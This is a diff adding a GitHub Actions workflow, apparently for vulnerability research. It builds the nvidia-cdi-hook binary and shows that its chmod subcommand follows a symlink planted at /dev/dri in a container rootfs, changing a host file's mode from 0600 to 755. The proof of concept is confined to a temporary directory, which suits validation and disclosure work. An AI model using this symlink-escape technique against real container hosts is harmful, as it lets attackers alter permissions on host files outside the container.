@@ -1,0 +1,61 @@
+name: KM1 chmod symlink binary v1.20.2
+
+on:
+  push:
+    branches:
+      - research/km1-chmod-symlink-v1.20.2-20261214
+
+permissions:
+  contents: read
+
+jobs:
+  validate-binary:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout exact research branch
+        uses: actions/checkout@d23441a48e516b6c34aea4fa41551a30e30af803 # v6
+
+      - name: Resolve repository Go version
+        run: |
+          GOLANG_VERSION=$(./hack/golang-version.sh)
+          echo "GOLANG_VERSION=${GOLANG_VERSION##GOLANG_VERSION := }" >> "$GITHUB_ENV"
+
+      - name: Install Go
+        uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7
+        with:
+          go-version: ${{ env.GOLANG_VERSION }}
+
+      - name: Build released hook and validate outside-root chmod
+        shell: bash
+        run: |
+          set -euo pipefail
+          git merge-base --is-ancestor adbd28c39b60f8eb7e03115b5ac61e58703f0ce7 HEAD
+
+          base="$RUNNER_TEMP/km1-chmod-boundary"
+          rootfs="$base/rootfs"
+          hostdir="$base/host"
+          victim="$hostdir/victim"
+          state="$base/state.json"
+          hook="$base/nvidia-cdi-hook"
+
+          mkdir -p "$rootfs/dev" "$hostdir"
+          printf 'sentinel\n' > "$victim"
+          chmod 0600 "$victim"
+          ln -s "$victim" "$rootfs/dev/dri"
+          printf '{"root":"%s"}\n' "$rootfs" > "$state"
+
+          go build -o "$hook" ./cmd/nvidia-cdi-hook
+
+          echo "BASELINE=$(git describe --tags --always --dirty)"
+          echo "HOOK_SHA256=$(sha256sum "$hook" | awk '{print $1}')"
+          echo "ROOTFS_LINK=$(readlink "$rootfs/dev/dri")"
+          echo "MODE_BEFORE=$(stat -c '%a' "$victim")"
+
+          "$hook" chmod \
+            --mode 755 \
+            --path /dev/dri \
+            --container-spec "$state"
+
+          mode_after=$(stat -c '%a' "$victim")
+          echo "MODE_AFTER=$mode_after"
+          test "$mode_after" = 755
